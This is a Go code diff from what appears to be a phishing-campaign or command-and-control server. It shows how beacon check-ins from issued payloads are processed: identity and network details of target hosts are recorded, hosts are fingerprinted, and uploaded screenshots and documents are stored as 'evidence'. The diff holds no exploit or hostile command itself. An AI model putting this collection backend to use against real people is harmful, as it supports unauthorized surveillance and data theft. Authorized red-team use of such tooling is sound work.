+		if !recordSeen[inst] {
+			mappedInsts = append(mappedInsts, inst)
+		}
+	}
+	sort.Strings(mappedInsts)
+	for _, inst := range mappedInsts {
+		data := mapped[inst]
+		observations = append(observations, domainagent.Observation{
+			RunID: run.ID, PayloadID: issued.PayloadID, Instance: inst, ModuleType: instType[inst],
+			SchemaVersion: 1, DataJSON: mustJSON(data), CapturedAt: now,
+		})
+		projectCanonical(instType[inst], data, &hostInfo)
+	}
+	if len(observations) == 0 && len(decoded.Artifacts) == 0 {
+		return
+	}
+	hostInfo.PublicIP = sourceIP
+	// Compute fingerprint BEFORE filling the display fallback "Unknown", so
+	// hosts without hostname/MAC still isolate by payload_id ("unknown|<pid>").
+	fingerprint := hostFingerprint(hostInfo, issued.PayloadID)
+	if hostInfo.Hostname == "" && hostInfo.InternalIPs == "" && hostInfo.MACs == "" {
+		hostInfo.Hostname = "Unknown"
+	}
+	host, _, err := s.store.UpsertHost(ctx, domainagent.Host{
+		Fingerprint: fingerprint, Hostname: hostInfo.Hostname, Username: hostInfo.Username,
+		Domain: hostInfo.Domain, OSVersion: hostInfo.OSVersion, MACAddresses: hostInfo.MACs,
+		InternalIPs: hostInfo.InternalIPs, PublicIP: sourceIP,
+	}, domainagent.HostPayloadLink{
+		PayloadID: issued.PayloadID, CampaignID: issued.CampaignID, TargetID: issued.TargetID,
+		TargetLabel: issued.TargetLabel,
+	})
+	if err != nil {
+		logutil.Warnf("beacon: upsert host: %v", err)
+		return
+	}
+	firstHostBind := run.HostID == ""
+	if run.HostID != "" && run.HostID != host.ID {
+		if oldHost, gerr := s.store.GetHost(ctx, run.HostID); gerr == nil && oldHost.Fingerprint == hostFingerprint(hostCanon{}, issued.PayloadID) {
+			if rerr := s.store.RebindHost(ctx, oldHost.ID, host.ID, issued.PayloadID); rerr == nil {
+				run.HostID = host.ID
+				firstHostBind = true
+			}
+		}
+	}
+	if err := s.store.SetRunHost(ctx, run.ID, host.ID); err != nil {
+		logutil.Warnf("beacon: bind run host: %v", err)
+		return
+	}
+	for _, o := range observations {
+		o.HostID = host.ID
+		if _, err := s.store.InsertObservation(ctx, o); err != nil {
+			logutil.Warnf("beacon: insert observation: %v", err)
+		}
+	}
+	for _, a := range decoded.Artifacts {
+		s.storeEvidence(ctx, issued.PayloadID, run.ID, host.ID, a.Category, a.Name, a.Data)
+	}
+	if firstHostBind {
+		s.publish(eventssvc.TypeBeaconCheckin, issued.CampaignID)
+		if issued.CampaignID != "" && issued.TargetID != "" {
+			meta, _ := json.Marshal(map[string]string{
+				"payload_id": issued.PayloadID, "host_id": host.ID,
+				"hostname": host.Hostname, "username": host.Username, "os_version": host.OSVersion,
+			})
+			_ = s.store.WriteCampaignEvent(ctx, store.CampaignEvent{
+				CampaignID: issued.CampaignID, TargetID: issued.TargetID,
+				EventType: string(domaintracking.EventPayloadExecuted), IP: sourceIP, MetadataJSON: string(meta),
+			})
+		}
+	}
+}
+
+func (s *Service) processArtifact(ctx context.Context, issued domainagent.IssuedPayload, run domainagent.PayloadRun, body []byte, sourceIP string) {
+	art, err := ParseArtifactBody(body)
+	if err != nil {
+		return
+	}
+	if len(art.Data) > maxEvidenceBytes {
+		return
+	}
+	hostID := run.HostID
+	if hostID == "" {
+		fingerprint := hostFingerprint(hostCanon{}, issued.PayloadID)
+		host, _, herr := s.store.UpsertHost(ctx, domainagent.Host{
+			Fingerprint: fingerprint, Hostname: "Unknown", PublicIP: sourceIP,
+		}, domainagent.HostPayloadLink{
+			PayloadID: issued.PayloadID, CampaignID: issued.CampaignID, TargetID: issued.TargetID, TargetLabel: issued.TargetLabel,
+		})
+		if herr == nil {
+			hostID = host.ID
+			_ = s.store.SetRunHost(ctx, run.ID, hostID)
+		}
+	}
+	s.storeEvidence(ctx, issued.PayloadID, run.ID, hostID, art.Category, art.Name, art.Data)
+}
+
+func (s *Service) storeEvidence(ctx context.Context, payloadID, runID, hostID, category, name string, data []byte) {
+	if strings.TrimSpace(s.evidenceDir) == "" {
+		return
+	}
+	cat := strings.TrimSpace(category)
+	switch cat {
+	case "screenshots", "截图", "evidence", "letters":
 	default:
+		cat = "evidence"
 	}
-}
-
-type evidenceMeta struct {
-	PayloadID string `json:"载荷ID"`
-	Name      string `json:"name"`
-	Category  string `json:"category"`
-}
-
-func parseEvidenceMeta(plaintext []byte) (evidenceMeta, []byte, bool) {
-	var meta evidenceMeta
-	if len(plaintext) < 2 {
-		return meta, nil, false
-	}
-	metaLen := int(plaintext[0])<<8 | int(plaintext[1])
-	if metaLen > len(plaintext)-2 || metaLen > 4096 || json.Unmarshal(plaintext[2:2+metaLen], &meta) != nil {
-		return meta, nil, false
-	}
-	return meta, plaintext[2+metaLen:], true
-}
-
-func (s *Service) storeEvidenceFile(payloadID string, meta evidenceMeta, fileBytes []byte) {
-	if strings.TrimSpace(s.evidenceDirPath()) == "" {
+	safeName, err := attachmentfile.SafeStorageName(name)
+	if err != nil || safeName == "" {
 		return
 	}
-	if _, ok := allowedEvidenceCategories[meta.Category]; !ok {
+	safeName = strings.ReplaceAll(safeName, "\\", "_")
+	safeName = filepath.Base(safeName)
+	ext := strings.ToLower(filepath.Ext(safeName))
+	if !allowedEvidenceExtensions[ext] {
 		return
 	}
-	safeName, err := attachmentfile.SafeStorageName(meta.Name)
-	if _, extOK := allowedEvidenceExtensions[strings.ToLower(filepath.Ext(safeName))]; err != nil || safeName == "" || !extOK {
+	storageName := safeName
+	dir := filepath.Join(s.evidenceDir, cat, payloadID)
+	if err := os.MkdirAll(dir, 0o700); err != nil {
 		return
 	}
-	dir := filepath.Join(s.evidenceDirPath(), meta.Category, payloadID)
-	if os.MkdirAll(dir, 0o700) != nil {
-		return
+	path := filepath.Join(dir, storageName)
+	if _, err := os.Stat(path); err == nil {
+		storageName = strings.TrimSuffix(safeName, ext) + "_" + hex.EncodeToString(randomBytes(4)) + ext
+		path = filepath.Join(dir, storageName)
 	}
-	path := filepath.Join(dir, safeName)
 	f, err := os.OpenFile(path, os.O_WRONLY|os.O_CREATE|os.O_EXCL, 0o600)
 	if err != nil {
 		return
 	}
-	_, werr := f.Write(fileBytes)
-	if cerr := f.Close(); werr != nil || cerr != nil {
+	_, werr := f.Write(data)
+	cerr := f.Close()
+	if werr != nil || cerr != nil {
 		_ = os.Remove(path)
 		return
 	}
-	s.pruneEvidence(meta.Category, payloadID)
+	sum := sha256.Sum256(data)
+	_, _ = s.store.InsertEvidence(ctx, domainagent.Evidence{
+		PayloadID: payloadID, RunID: runID, HostID: hostID, Category: cat,
+		Name: safeName, StorageName: storageName, ContentType: contentTypeForExt(ext),
+		SizeBytes: int64(len(data)), SHA256: hex.EncodeToString(sum[:]),
+	})
+	s.pruneEvidence(cat, payloadID)
 }
 
 func (s *Service) pruneEvidence(category, payloadID string) {
-	const (
-		maxFiles  = 100
-		keepFiles = 80
-		grace     = 10 * time.Minute
-	)
-	dir := filepath.Join(s.evidenceDirPath(), category, payloadID)
-	entries, err := os.ReadDir(dir)
-	if err != nil || len(entries) <= maxFiles {
+	dir := filepath.Join(s.evidenceDir, category, payloadID)
+	removed, kept, err := s.store.PruneOldestEvidenceByPayload(context.Background(), payloadID, category, evidenceMaxFiles, evidenceKeepFiles)
+	if err == nil {
+		for _, name := range removed {
+			_ = os.Remove(filepath.Join(dir, name))
+		}
+	}
+	entries, rerr := os.ReadDir(dir)
+	if rerr != nil || len(entries) <= evidenceMaxFiles {
 		return
 	}
-	protected, err := s.store.ListReferencedScreenshotFiles(context.Background())
-	if err != nil {
-		return
+	protected := make(map[string]bool, len(kept))
+	for _, n := range kept {
+		protected[n] = true
 	}
-	now := time.Now()
-	type evFile struct {
+	type ev struct {
 		name string
 		mod  time.Time
 	}
-	files := make([]evFile, 0, len(entries))
+	var files []ev
 	for _, e := range entries {
 		if e.IsDir() {
 			continue
 		}
 		if info, err := e.Info(); err == nil {
-			files = append(files, evFile{e.Name(), info.ModTime()})
+			files = append(files, ev{e.Name(), info.ModTime()})
 		}
 	}
 	sort.Slice(files, func(i, j int) bool { return files[i].mod.Before(files[j].mod) })
-	for remaining, i := len(files), 0; i < len(files) && remaining > keepFiles; i++ {
-		f := files[i]
-		if _, ok := protected[f.name]; ok || now.Sub(f.mod) < grace {
+	for i := 0; i < len(files) && len(files)-i > evidenceKeepFiles; i++ {
+		if protected[files[i].name] || time.Since(files[i].mod) < 10*time.Minute {
 			continue
 		}
-		if os.Remove(filepath.Join(dir, f.name)) == nil {
-			remaining--
+		_ = os.Remove(filepath.Join(dir, files[i].name))
+	}
+}
+
+func mustJSON(v any) string {
+	b, err := json.Marshal(v)
+	if err != nil {
+		return "{}"
+	}
+	return string(b)
+}
+
+type hostCanon struct {
+	Hostname, Username, Domain, OSVersion, MACs, InternalIPs, PublicIP string
+}
+
+func projectCanonical(moduleType string, data map[string]any, h *hostCanon) {
+	str := func(key string) string {
+		v, ok := data[key]
+		if !ok || v == nil {
+			return ""
+		}
+		switch x := v.(type) {
+		case string:
+			return x
+		default:
+			b, _ := json.Marshal(x)
+			return string(b)
 		}
 	}
+	switch moduleType {
+	case "system.identity":
+		if v := str("hostname"); v != "" && h.Hostname == "" {
+			h.Hostname = v
+		}
+		if v := str("username"); v != "" && h.Username == "" {
+			h.Username = v
+		}
+		if v := str("domain"); v != "" && h.Domain == "" {
+			h.Domain = v
+		}
+	case "system.os":
+		if v := str("os_version"); v != "" && h.OSVersion == "" {
+			h.OSVersion = v
+		}
+	case "system.network":
+		if v := str("mac_addresses"); v != "" && h.MACs == "" {
+			h.MACs = v
+		}
+		if v := str("internal_ips"); v != "" && h.InternalIPs == "" {
+			h.InternalIPs = v
+		}
+	}
+}
+
+func hostFingerprint(h hostCanon, fallback string) string {
+	host := strings.ToLower(strings.TrimSpace(h.Hostname))
+	macs := normalizeMACList(h.MACs)
+	if host == "" && macs == "" {
+		return "unknown|" + fallback
+	}
+	return host + "|" + macs
+}
+
+func normalizeMACList(raw string) string {
+	parts := strings.FieldsFunc(raw, func(r rune) bool { return r == ',' || r == ';' || r == ' ' })
+	seen := map[string]bool{}
+	var out []string
+	for _, p := range parts {
+		p = strings.ToUpper(strings.TrimSpace(p))
+		if p == "" || p == "00:00:00:00:00:00" || seen[p] {
+			continue
+		}
+		seen[p] = true
+		out = append(out, p)
+	}
+	sort.Strings(out)
+	return strings.Join(out, ",")
+}
+
+var allowedEvidenceExtensions = map[string]bool{
+	".jpg": true, ".jpeg": true, ".png": true, ".gif": true, ".bmp": true, ".webp": true,
+	".pdf": true, ".txt": true, ".csv": true, ".log": true,
+	".doc": true, ".docx": true, ".xls": true, ".xlsx": true, ".ppt": true, ".pptx": true,
+	".zip": true, ".7z": true, ".gz": true, ".mp4": true,
+}
+
+func contentTypeForExt(ext string) string {
+	switch ext {
+	case ".jpg", ".jpeg":
+		return "image/jpeg"
+	case ".png":
+		return "image/png"
+	case ".gif":
+		return "image/gif"
+	case ".bmp":
+		return "image/bmp"
+	case ".webp":
+		return "image/webp"
+	case ".pdf":
+		return "application/pdf"
+	case ".txt", ".csv", ".log":
+		return "text/plain; charset=utf-8"
+	}
+	if ct := mime.TypeByExtension(ext); ct != "" {
+		return ct
+	}
+	return "application/octet-stream"
+}
+
+func randomBytes(n int) []byte {
+	b := make([]byte, n)
+	_, _ = io.ReadFull(rand.Reader, b)
+	return b
 }
 
 func ValidPayloadID(id string) bool { return validPayloadID(id) }
@@ -813,22 +823,11 @@ func validPayloadID(id string) bool {
 	return !allZero
 }
 
-func peekFramePayloadID(typ byte, plaintext []byte) (string, bool) {
-	switch typ {
-	case CallbackTypeJSON:
-		var probe struct {
-			PayloadID string `json:"载荷ID"`
-		}
-		if json.Unmarshal(plaintext, &probe) != nil {
-			return "", false
-		}
-		return probe.PayloadID, probe.PayloadID != ""
-	case CallbackTypeFile:
-		meta, _, ok := parseEvidenceMeta(plaintext)
-		return meta.PayloadID, ok && meta.PayloadID != ""
-	default:
-		return "", false
+func remoteHost(addr string) string {
+	if host, _, err := net.SplitHostPort(addr); err == nil {
+		return host
 	}
+	return addr
 }
 
 type perIPListener struct {
@@ -839,7 +838,7 @@ type perIPListener struct {
 }
 
 func newPerIPListener(ln net.Listener, cap int) *perIPListener {
-	return &perIPListener{Listener: ln, counts: make(map[string]int), cap: cap}
+	return &perIPListener{Listener: ln, counts: map[string]int{}, cap: cap}
 }
 
 func (l *perIPListener) Accept() (net.Conn, error) {
@@ -848,7 +847,7 @@ func (l *perIPListener) Accept() (net.Conn, error) {
 		if err != nil {
 			return nil, err
 		}
-		ip := remoteIP(conn)
+		ip := remoteHost(conn.RemoteAddr().String())
 		l.mu.Lock()
 		if l.counts[ip] >= l.cap {
 			l.mu.Unlock()
@@ -863,7 +862,8 @@ func (l *perIPListener) Accept() (net.Conn, error) {
 
 func (l *perIPListener) release(ip string) {
 	l.mu.Lock()
-	if l.counts[ip]--; l.counts[ip] <= 0 {
+	l.counts[ip]--
+	if l.counts[ip] <= 0 {
 		delete(l.counts, ip)
 	}
 	l.mu.Unlock()
@@ -879,14 +879,4 @@ type countingConn struct {
 func (c *countingConn) Close() error {
 	c.once.Do(func() { c.listener.release(c.ip) })
 	return c.Conn.Close()
-}
-
-func remoteIP(conn net.Conn) string {
-	if addr, ok := conn.RemoteAddr().(*net.TCPAddr); ok {
-		return addr.IP.String()
-	}
-	if host, _, err := net.SplitHostPort(conn.RemoteAddr().String()); err == nil {
-		return host
-	}
-	return conn.RemoteAddr().String()
 }
